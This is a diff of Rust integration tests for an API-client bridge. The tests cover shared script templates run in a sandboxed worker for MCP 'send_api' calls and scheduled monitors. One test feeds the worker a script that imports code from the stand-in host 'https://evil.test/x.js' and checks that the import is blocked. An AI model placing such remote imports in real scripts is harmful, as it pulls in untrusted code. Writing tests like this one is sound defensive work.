@@ -12,7 +12,9 @@ use cyberapi_bridge::script_worker::SubprocessScriptRunner;
 use cyberapi_bridge::{Bridge, MonitorOptions};
 use cyberapi_core::Timestamp;
 use cyberapi_core::directory::NewMcpToken;
-use cyberapi_core::model::{ApiCategory, ApiSetting, HttpMethod, HttpRequest, Variable, VariableCategory};
+use cyberapi_core::model::{
+    ApiCategory, ApiSetting, HttpMethod, HttpRequest, ProjectSettings, Variable, VariableCategory,
+};
 use cyberapi_core::monitor::{ChannelInput, ChannelKind, MonitorInput};
 use cyberapi_core::run_record::{CheckKind, RunRecord, StepStatus};
 use cyberapi_core::script::{
@@ -147,6 +149,54 @@ async fn worker_omits_response_bodies_above_2mib() {
         "expected omitted-body error on pm.response.text(): {:?}",
         out.runtime
     );
+}
+
+#[tokio::test]
+async fn worker_evaluates_shared_script_template_calls_and_blocks_import() {
+    use cyberapi_core::script::{SharedTemplateCall, SharedTemplateOutcome};
+
+    let runner = worker_runner();
+    let out = runner
+        .run_phase(ScriptPhaseInput {
+            phase: ScriptPhase::PreRequest,
+            shared_layers: vec![
+                ScriptLayer {
+                    scope: ScriptScope::Project,
+                    source: "export function fmt(x) { return '[' + x + ']'; }".into(),
+                },
+                ScriptLayer {
+                    scope: ScriptScope::Folder {
+                        id: ItemId::new("f1"),
+                        name: "Auth".into(),
+                    },
+                    source: "export function sign(a, b) { return fmt(a + ':' + b); }".into(),
+                },
+            ],
+            template_calls: vec![SharedTemplateCall {
+                name: "sign".into(),
+                args: vec!["u1".into(), "ok".into()],
+            }],
+            ..Default::default()
+        })
+        .await;
+    assert_eq!(out.error, None);
+    assert_eq!(out.template_results, [SharedTemplateOutcome::Value("[u1:ok]".into())]);
+
+    let blocked = runner
+        .run_phase(ScriptPhaseInput {
+            phase: ScriptPhase::PreRequest,
+            shared_layers: vec![ScriptLayer {
+                scope: ScriptScope::Project,
+                source: "import x from 'https://evil.test/x.js'; export function sign() { return x; }".into(),
+            }],
+            template_calls: vec![SharedTemplateCall {
+                name: "sign".into(),
+                args: vec![],
+            }],
+            ..Default::default()
+        })
+        .await;
+    assert_eq!(blocked.error.expect("blocked").kind, ScriptErrorKind::ForbiddenApi);
 }
 
 async fn isolated_postgres(name_prefix: &str) -> Option<SqlStore> {
@@ -619,4 +669,175 @@ async fn postgres_mcp_send_api_runs_isolated_worker_and_persists_runtime_values(
     .await
     .revision;
     assert_eq!(rev_after, rev_before, "MCP send_api must not bump project revision");
+}
+
+#[tokio::test]
+async fn postgres_bridge_worker_executes_shared_script_templates_for_mcp_and_monitors() {
+    let Some(store) = isolated_postgres("a13_shared_pg").await else {
+        return;
+    };
+
+    let mock_state = ScriptMockState::default();
+    let mock_router = Router::new()
+        .route("/use", get(use_token_handler))
+        .with_state(mock_state.clone());
+    let listener = tokio::net::TcpListener::bind("127.0.0.1:0").await.expect("bind");
+    let addr = listener.local_addr().expect("addr");
+    tokio::spawn(async move {
+        let _ = axum::serve(listener, mock_router).await;
+    });
+    let base = format!("http://{addr}");
+    let loopback: IpNet = "127.0.0.1/32".parse().expect("loopback");
+
+    let key_dir = tempfile::tempdir().expect("key dir");
+    let key_path = key_dir.path().join("monitor.key");
+    std::fs::write(&key_path, "b7".repeat(32)).expect("key");
+
+    let engine = Arc::new(NativeEngine::new(
+        tokio::runtime::Handle::current(),
+        TargetPolicy::PublicOnly {
+            allowed: vec![loopback],
+        },
+    ));
+    let bridge = Bridge::new(store.clone(), engine, SETUP_TOKEN.into(), false, String::new(), 8)
+        .with_monitors(MonitorOptions {
+            key_file: Some(key_path),
+            min_interval_secs: 300,
+            keep_runs: 10,
+            public_url: Some("https://api.example.test".into()),
+        })
+        .expect("monitors")
+        .with_script_worker_exe(PathBuf::from(env!("CARGO_BIN_EXE_cyberapi-bridge")), 8)
+        .expect("worker");
+    let app = bridge.router(None);
+    let cookie = setup_admin(&app).await;
+
+    let collection: cyberapi_core::model::Collection = store_rpc(
+        &app,
+        &cookie,
+        Call::CollectionsCreate {
+            input: NewCollection {
+                name: "SharedBridge".into(),
+                ..Default::default()
+            },
+        },
+    )
+    .await;
+    let api_id = ItemId::new("01SHAPI0000000000000000001");
+    let config = ProjectConfig {
+        name: "SharedBridge".into(),
+        settings: ProjectSettings {
+            shared_script: r#"
+                export function sign(payload) {
+                    return CryptoJS.HmacSHA256(payload, "k").toString(CryptoJS.enc.Hex);
+                }
+            "#
+            .to_string(),
+            ..Default::default()
+        },
+        apis: vec![ApiSetting {
+            id: api_id.clone(),
+            collection: collection.id.clone(),
+            name: "Signed".into(),
+            category: ApiCategory::Http,
+            request: HttpRequest {
+                method: HttpMethod::Get,
+                uri: format!("{base}/use"),
+                headers: vec![cyberapi_core::model::KvParam {
+                    key: "X-Script-Sig".into(),
+                    value: "{{sign(hello)}}".into(),
+                    enabled: true,
+                    ..Default::default()
+                }],
+                ..Default::default()
+            },
+            ..Default::default()
+        }],
+        top_order: vec![api_id.clone()],
+        ..Default::default()
+    };
+    store_rpc::<u64>(
+        &app,
+        &cookie,
+        Call::TreeReplace {
+            collection: collection.id.clone(),
+            config,
+            base: None,
+        },
+    )
+    .await;
+
+    // 1. MCP send_api resolves shared-script template call in --script-worker
+    let issued: cyberapi_core::directory::IssuedMcpToken = store_rpc(
+        &app,
+        &cookie,
+        Call::DirectoryIssueMcpToken {
+            input: NewMcpToken {
+                name: "shared".into(),
+                days: Some(30),
+                can_send: true,
+                can_write: false,
+            },
+        },
+    )
+    .await;
+    let rpc = json!({
+        "jsonrpc": "2.0",
+        "id": 1,
+        "method": "tools/call",
+        "params": {
+            "name": "send_api",
+            "arguments": {
+                "project": collection.id,
+                "api": api_id,
+            }
+        }
+    });
+    let mcp_req = Request::builder()
+        .method("POST")
+        .uri("/v1/mcp")
+        .header(header::CONTENT_TYPE, "application/json")
+        .header(header::AUTHORIZATION, format!("Bearer {}", issued.secret))
+        .body(Body::from(rpc.to_string()))
+        .expect("mcp req");
+    let mcp_resp = app.clone().oneshot(mcp_req).await.expect("mcp resp");
+    assert_eq!(mcp_resp.status(), StatusCode::OK);
+    let body_bytes = mcp_resp.into_body().collect().await.expect("body").to_bytes();
+    let rpc_json: Value = serde_json::from_slice(&body_bytes).expect("rpc json");
+    assert_ne!(rpc_json["result"]["isError"], json!(true), "{rpc_json}");
+    assert_eq!(mock_state.seen_header.lock().expect("sig").len(), 1);
+    assert!(
+        mock_state.seen_header.lock().expect("sig")[0]
+            .as_deref()
+            .is_some_and(|s| s.len() == 64),
+        "expected HMAC-SHA256 hex header from shared template in worker"
+    );
+
+    // 2. Monitor run executes shared-script template call in --script-worker
+    let monitor: cyberapi_core::monitor::Monitor = store_rpc(
+        &app,
+        &cookie,
+        Call::MonitorsCreate {
+            collection: collection.id.clone(),
+            input: MonitorInput {
+                name: "Shared Monitor".into(),
+                cron: "*/5 * * * *".into(),
+                enabled: true,
+                ..Default::default()
+            },
+        },
+    )
+    .await;
+    let record: RunRecord = store_rpc(
+        &app,
+        &cookie,
+        Call::MonitorsTrigger {
+            collection: collection.id,
+            id: monitor.id,
+        },
+    )
+    .await;
+    assert_eq!(record.steps.len(), 1);
+    assert_eq!(record.steps[0].outcome, StepStatus::Passed);
+    assert_eq!(mock_state.seen_header.lock().expect("sig").len(), 2);
 }
